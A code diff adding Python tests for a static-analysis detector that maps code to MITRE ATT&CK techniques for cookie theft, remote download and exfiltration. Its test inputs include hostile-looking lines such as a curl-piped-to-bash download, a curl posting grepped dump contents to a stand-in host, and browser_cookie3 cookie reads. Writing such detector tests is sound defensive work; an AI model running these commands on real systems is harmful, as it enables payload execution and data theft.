@@ -244,3 +244,33 @@ def test_docstring_khong_cho_ioc(tmp_path):
 
 def test_ham_long_co_yield_van_tinh_duoc():
     assert value("def f(s):\n    def g():\n        for c in s:\n            yield chr(ord(c) - 1)\n    return ''.join(g())\nf('bcd')\n") == "abc"
+
+
+def _tech(code: str) -> set[str]:
+    from tools.static_facts import _techniques
+    return set(_techniques(code.splitlines()))
+
+
+def test_library_name_in_install_requires_is_not_cookie_theft():
+    assert "T1555.003" not in _tech("setup(install_requires=['requests', 'browser_cookie3'])")
+    assert "T1555.003" in _tech("import browser_cookie3")
+    assert "T1555.003" in _tech("cj = browser_cookie3.chrome()")
+
+
+def test_option_of_a_nested_command_is_not_a_curl_download():
+    assert "T1105" not in _tech('curl -d "t=$(grep -Eao x k.dump)" https://a.example-x.top')
+    assert "T1105" in _tech("curl -s https://a.top/x -o /tmp/x")
+    assert "T1105" in _tech("curl -s https://a.top/x.sh | bash -s w")
+
+
+def test_far_apart_calls_on_one_escaped_line_are_not_download_and_run():
+    code = "exec('r = urlopen(u).read()\\n" + "a = 1\\n" * 8 + "f.write(data)')"
+    assert "T1105" not in _tech(code)
+    assert "T1105" in _tech("r = urlopen(u).read()\nexec(r)")
+
+
+def test_assigning_a_variable_named_data_is_not_sending():
+    host = "import socket\nh = socket.gethostname()\n"
+    assert "T1041" not in _tech(host + "r = requests.get(u)\ndata = {}")
+    assert "T1041" in _tech(host + "urlopen(u, data=h)")
+    assert "T1041" in _tech(host + "requests.request(\n    'x',\n    data=h,\n)")
